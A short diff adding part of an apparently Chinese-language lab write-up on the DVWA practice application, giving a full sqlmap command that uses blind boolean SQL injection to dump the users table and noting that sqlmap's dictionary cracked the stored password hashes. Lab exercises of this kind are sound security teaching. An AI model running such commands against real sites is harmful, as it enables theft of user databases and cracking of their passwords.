@@ -1,0 +1,5 @@
+python sqlmap.py -u "http://172.17.0.13:13410/vulnerabilities/sqli_blind/?id=1&Submit=Submit#" --cookie="security=low; PHPSESSID=ldbfnudfopfremu76bb8di9l13" --technique=B --prefix="'" --batch -D dvwa -T users --dump
+
+最后用dump爆出users表中的所有内容
+
+截图中可以发现，密码信息似乎用hash函数进行了混淆，但是sqlmap自带的字典仍然迅速将其进行了破解
